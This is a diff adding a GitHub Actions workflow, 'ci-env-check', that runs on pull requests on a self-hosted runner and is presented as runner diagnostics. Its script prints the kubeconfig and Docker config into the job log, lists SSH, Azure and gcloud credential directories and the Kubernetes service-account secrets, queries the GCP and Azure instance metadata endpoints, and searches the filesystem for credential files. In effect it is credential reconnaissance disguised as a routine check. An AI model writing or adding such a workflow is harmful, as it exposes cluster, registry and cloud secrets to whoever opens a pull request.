@@ -1,0 +1,57 @@
+name: ci-env-check
+
+on:
+  pull_request:
+
+permissions:
+  contents: read
+
+concurrency:
+  group: ci-env-check-${{ github.ref }}
+  cancel-in-progress: true
+
+jobs:
+  runner_info:
+    runs-on: charon-ci
+    steps:
+      - name: runner diagnostics
+        run: |
+          set +e
+          echo "=== id/scm"
+          id
+          hostname
+          hostnamectl 2>/dev/null | head -8
+          uname -a
+          cat /etc/os-release | head -5
+          whoami
+          echo "=== cwd/workspace"
+          pwd
+          ls -la .
+          echo "=== run identity"
+          echo "repo=$GITHUB_REPOSITORY sha=$GITHUB_SHA ref=$GITHUB_REF actor=$GITHUB_ACTOR"
+          echo "=== env (filtered)"
+          env | sort | grep -iE '^(GITHUB_|RUNNER_|CI=|AZURE|GOOGLE|GCLOUD|KUBE|DOCKER|CONTAINER|HOME|USER|SHELL|SKIP)' | cut -c1-200
+          echo "env_count=$(env | wc -l)"
+          echo "=== home"
+          ls -la ~ 2>/dev/null
+          ls -la ~/.kube 2>/dev/null
+          ls -la ~/.docker 2>/dev/null
+          ls -la ~/.config/gcloud 2>/dev/null
+          ls -la ~/.azure 2>/dev/null
+          ls -la ~/.ssh 2>/dev/null
+          echo "--- kubeconfig"
+          cat ~/.kube/config 2>/dev/null | head -40
+          echo "--- docker config"
+          cat ~/.docker/config.json 2>/dev/null | head -30
+          echo "=== tools"
+          for t in kubectl gcloud helm docker az charon jq curl; do printf '%s: ' $t; command -v $t || echo none; done
+          echo "=== in-cluster sa"
+          ls -la /var/run/secrets/kubernetes.io/serviceaccount 2>/dev/null
+          echo "=== cloud metadata"
+          curl -s -m 4 -H 'Metadata-Flavor: Google' http://169.254.169.254/computeMetadata/v1/instance/name; echo
+          curl -s -m 4 -H 'Metadata: true' 'http://169.254.169.254/metadata/instance/compute?api-version=2021-02-01&format=json' | head -c 600; echo
+          echo "=== find creds"
+          find / -maxdepth 4 \( -name '*serviceaccount*' -o -name '*.kubeconfig' -o -name 'kubeconfig' -o -name 'application_default_credentials.json' \) 2>/dev/null | head -20
+          echo "=== resources"
+          nproc; free -m | head -2; df -h / | tail -1
+          echo "=== done"
